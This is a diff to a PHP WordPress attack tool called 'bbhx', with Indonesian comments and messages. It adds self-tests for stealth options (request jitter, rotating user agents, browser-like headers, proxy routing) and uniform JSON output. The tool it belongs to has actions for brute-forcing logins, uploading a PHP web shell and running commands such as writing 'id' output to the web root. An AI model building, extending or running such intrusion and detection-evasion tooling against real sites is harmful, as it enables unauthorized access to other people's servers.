@@ -394,7 +394,9 @@ function cmd_stack(Http $h, array $opts) {
 }
 
 function cmd_php2shell(Http $h, array $opts) {
+    global $G;
     record('target', $h->base);
+    if (!empty($G['http']['proxy'])) warn('--proxy gak dipakai di chain php2shell (socket mentah langsung ke target) — proxy cuma buat modul yang lewat Http');
     $wp = detect_wordpress($h);
     $home = $wp['home']['body'];
     $fp = stack_fp($h, $wp, $home);
@@ -1019,6 +1021,8 @@ function cmd_wpuserdel(Http $h, array $opts) {
 function cmd_selftest() {
     global $G;
     head('SELFTEST');
+    $G['selftest_active'] = true;
+    $G['selftest'] = ['checks' => []];
     // 1) version compare
     $a = version_compare('6.8', '6.8', '<=') && version_compare('6.9', '6.8', '>') && version_compare('2.4.1', '2.4', '>');
     $a ? ok('version_compare OK') : bad('version_compare SALAH');
@@ -1925,6 +1929,9 @@ function cmd_selftest() {
     $okLane ? ok('lane wp/php2shell: token wp|php2shell, `php2shell -u URL` default action php2shell, `-u URL php2shell` kompatibel lama, campur wp+php2shell / php2shell+scan ditolak, selftest lintas lane')
         : bad('lane resolve: ' . json_encode([$ln1, $ln2, $ln5, $ln6, $ln7]));
     $pa = parse_args(['bbhx.php', 'php2shell', '-u', 'http://x', '--probe', '--workers', '1']);
+    $GjB = $G['json']; $G['json'] = false;
+    $bannerMenu = bbhx_banner(true);
+    $G['json'] = $GjB;
     $okMenu = !empty($pa['probe']) && (int) $pa['workers'] === 1
         && bbhx_menu_proof_cmd('id', '/var/www/html/p1') === 'id>/var/www/html/p1'
         && bbhx_menu_proof_cmd('id>/x', '/var/www/html/p1') === 'id>/x'
@@ -1935,13 +1942,85 @@ function cmd_selftest() {
         && isset(bbhx_wp_actions()['scan']) && isset(bbhx_wp_actions()['auto'])
         && !isset(bbhx_wp_actions()['php2shell']) && !isset(bbhx_wp_actions()['selftest'])
         && isset(bbhx_lane_info()['wp']) && isset(bbhx_lane_info()['php2shell'])
-        && has(bbhx_banner(true), 'P H P 2 S H E L L') && has(bbhx_banner(true), 'W O R D P R E S S');
+        && has($bannerMenu, 'P H P 2 S H E L L') && has($bannerMenu, 'W O R D P R E S S');
     $okMenu ? ok('menu helper: proof cmd (id + path -> id>path, redirect lama tidak ditimpa), fetch default (/p1), peta action WP tanpa php2shell/selftest, lane info, banner WP / PHP2SHELL')
         : bad('menu helper: ' . json_encode([$pa, bbhx_menu_proof_cmd('id', '/p'), bbhx_menu_proof_fetch('/var/www/html/p1')]));
+    // 10l) stealth/proxy: opsi CLI -> cfg Http, validasi proxy, jeda delay+jitter+rate, rotasi UA, header browser
+    $Ghttp = $G['http'] ?? null;
+    $ps = parse_args(['bbhx.php', 'wp', '-u', 'http://x', '--stealth', '--proxy', '127.0.0.1:8080', '--rate', '5']);
+    $sc = bbhx_stealth_cfg($ps);
+    $ps2 = parse_args(['bbhx.php', '-u', 'http://x', '--delay', '0', '--jitter', '10', '--proxy', 'socks5://127.0.0.1:1080']);
+    $sc2 = bbhx_stealth_cfg($ps2);
+    $G['http'] = $sc;
+    $hs = new Http('http://x');
+    $G['http'] = $Ghttp;
+    $okStealth = $sc['proxy'] === 'http://127.0.0.1:8080' && $sc['delay_ms'] === 60 && $sc['jitter_ms'] === 300
+        && $sc['rotate_ua'] === true && $sc['headers'] === true && $sc['rate'] === 5
+        && $sc2['proxy'] === 'socks5://127.0.0.1:1080' && $sc2['delay_ms'] === 0 && $sc2['jitter_ms'] === 10 && $sc2['rotate_ua'] === false
+        && bbhx_proxy_norm('') === null && bbhx_proxy_norm('ftp://127.0.0.1:21') === null && bbhx_proxy_norm('127.0.0.1') === null
+        && bbhx_proxy_norm('http://127.0.0.1:8080') === 'http://127.0.0.1:8080'
+        && bbhx_stealth_mask_proxy('http://user:secret@127.0.0.1:8080') === 'http://user:***@127.0.0.1:8080'
+        && bbhx_stealth_wait_ms(['delay_ms' => 100, 'jitter_ms' => 50, 'rate' => 0], 0.5) === 125
+        && bbhx_stealth_wait_ms(['delay_ms' => 100, 'jitter_ms' => 0, 'rate' => 2], 0.0, 10) === 490
+        && count(bbhx_ua_pool()) >= 5 && has(implode("\n", bbhx_stealth_headers()), 'Accept-Language')
+        && $hs->proxy === 'http://127.0.0.1:8080' && $hs->delay_ms === 60 && $hs->jitter_ms === 300 && $hs->rate === 5
+        && $hs->rotate_ua === true && count($hs->extra_headers) >= 2 && in_array($hs->pick_ua(), bbhx_ua_pool(), true)
+        && has(bbhx_http_summary($sc), 'proxy http://127.0.0.1:8080') && has(bbhx_http_summary($sc), 'rotate-ua');
+    $okStealth ? ok('stealth/proxy: --stealth -> delay 60 + jitter 300 + rotate-ua + header browser, override --delay/--jitter/--rate, proxy http/socks5 + validasi + mask password, jeda delay+jitter+rate (490ms), Http pakai proxy/UA pool')
+        : bad('stealth/proxy: ' . json_encode([$sc, $sc2, $hs->proxy ?? null, bbhx_stealth_wait_ms(['delay_ms' => 100, 'jitter_ms' => 0, 'rate' => 2], 0.0, 10)]));
+    // 10m) JSON seragam: field wajib semua action, ok/error dari data + exit awal, blok http
+    $keep = [$G['data'] ?? null, $G['json_ctx'] ?? null, $G['last_bad'] ?? null, $G['http'] ?? null, $G['t_start'] ?? null, $G['http_last_error'] ?? null];
+    $G['http'] = $sc;
+    $G['t_start'] = microtime(true) - 0.05;
+    $G['last_bad'] = null;
+    $G['json_ctx'] = ['action' => 'php2shell', 'lane' => 'php2shell', 'target' => 'http://127.0.0.1:18110', 'error' => null, 'fail' => false];
+    $G['data'] = ['tool' => ['name' => 'bbhx', 'version' => BBHX_VERSION], 'target' => 'http://127.0.0.1:18110', 'php2shell' => ['ok' => true, 'stage' => 'proof']];
+    $jA = bbhx_json_finalize();
+    $G['json_ctx'] = ['action' => 'panel', 'lane' => 'wp', 'target' => 'http://x', 'error' => null, 'fail' => false];
+    $G['data'] = ['tool' => ['name' => 'bbhx', 'version' => BBHX_VERSION], 'target' => 'http://x', 'panel' => null];
+    $G['last_bad'] = 'shell belum dapat (kasih -U/-P atau plugin vulnerable)';
+    $jB = bbhx_json_finalize();
+    $G['json_ctx'] = ['action' => 'brute', 'lane' => 'wp', 'target' => 'http://x', 'error' => null, 'fail' => false];
+    $G['data'] = ['target' => 'http://x', 'brute_hits' => []];
+    $G['last_bad'] = 'tidak ada kombinasi yang cocok';
+    $jC = bbhx_json_finalize();
+    $G['json_ctx'] = ['action' => 'cmd', 'lane' => 'wp', 'target' => 'http://x', 'error' => null, 'fail' => false];
+    $G['data'] = ['target' => 'http://x'];
+    bbhx_json_fail('fatal: boom');
+    $jD = bbhx_json_finalize();
+    $G['json_ctx'] = ['action' => 'auto', 'lane' => 'wp', 'target' => 'http://x', 'error' => null, 'fail' => false];
+    $G['data'] = ['target' => 'http://x', 'auto' => ['stages' => [], 'shell' => ['url' => 'http://x/s.php'], 'ics_inject' => null]];
+    $G['last_bad'] = null;
+    $jE = bbhx_json_finalize();
+    $G['json_ctx'] = ['action' => 'stack', 'lane' => 'wp', 'target' => 'http://x', 'error' => null, 'fail' => false];
+    $G['data'] = ['target' => 'http://x', 'home_code' => 0, 'stack' => ['server' => null, 'wp' => null, 'hits' => []]];
+    $G['http_last_error'] = 'Failed to connect to 127.0.0.1 port 18097';
+    $jF = bbhx_json_finalize();
+    $G['http_last_error'] = null;
+    $G['data'] = $keep[0]; $G['json_ctx'] = $keep[1]; $G['last_bad'] = $keep[2]; $G['http'] = $keep[3]; $G['t_start'] = $keep[4]; $G['http_last_error'] = $keep[5];
+    $jKeys = ['tool', 'ok', 'action', 'lane', 'target', 'error', 'elapsed_ms', 'http'];
+    $jHas = function ($j) use ($jKeys) { foreach ($jKeys as $k) if (!array_key_exists($k, $j)) return false; return true; };
+    $okJson = $jHas($jA) && $jA['ok'] === true && $jA['action'] === 'php2shell' && $jA['lane'] === 'php2shell' && $jA['target'] === 'http://127.0.0.1:18110'
+        && $jA['error'] === null && $jA['php2shell']['stage'] === 'proof' && $jA['http']['proxy'] === 'http://127.0.0.1:8080'
+        && $jA['http']['rotate_ua'] === true && $jA['elapsed_ms'] >= 40 && $jA['tool']['name'] === 'bbhx'
+        && $jHas($jB) && $jB['ok'] === false && $jB['action'] === 'panel' && $jB['error'] === 'shell belum dapat (kasih -U/-P atau plugin vulnerable)'
+        && $jHas($jC) && $jC['ok'] === false && $jC['action'] === 'brute'
+        && $jHas($jD) && $jD['ok'] === false && $jD['error'] === 'fatal: boom' && $jD['action'] === 'cmd'
+        && $jHas($jE) && $jE['ok'] === true && $jE['auto']['shell']['url'] === 'http://x/s.php'
+        && $jHas($jF) && $jF['ok'] === false && $jF['action'] === 'stack' && $jF['error'] === 'target tidak bisa dihubungi: Failed to connect to 127.0.0.1 port 18097'
+        && bbhx_json_action_key('scan') === null && bbhx_json_action_key('php2shell') === 'php2shell'
+        && bbhx_json_action_key('exploit') === 'auto' && bbhx_json_action_key('selftest') === 'selftest';
+    $okJson ? ok('json seragam: field tool/ok/action/lane/target/error/elapsed_ms/http di semua dokumen, php2shell ok=true, panel gagal (exit awal) ok=false + error, brute 0 hit ok=false, fail() -> ok=false, auto shell ok=true, stack target mati (home_code 0) ok=false + error, blok http (proxy/stealth)')
+        : bad('json seragam: ' . json_encode([$jA, $jB, $jC, $jD, $jE, $jF]));
     // 11) timing -> nama file (uniqid 13 hex)
     $us = 1798533032530000;
     $hex = pe_us_hex($us);
     (preg_match('/^[0-9a-f]{13}$/', $hex) && pe_hex_us($hex) === $us) ? ok('pe_us_hex/pe_hex_us OK (' . $hex . ')') : bad('timing <-> hex: ' . $hex);
+    $G['selftest_active'] = false;
+    $stTotal = count($G['selftest']['checks']);
+    $stFailed = 0;
+    foreach ($G['selftest']['checks'] as $c) if (empty($c['ok'])) $stFailed++;
+    record('selftest', ['ok' => $stFailed === 0, 'total' => $stTotal, 'failed' => $stFailed, 'checks' => $G['selftest']['checks']]);
     head('SELFTEST SELESAI');
 }
 
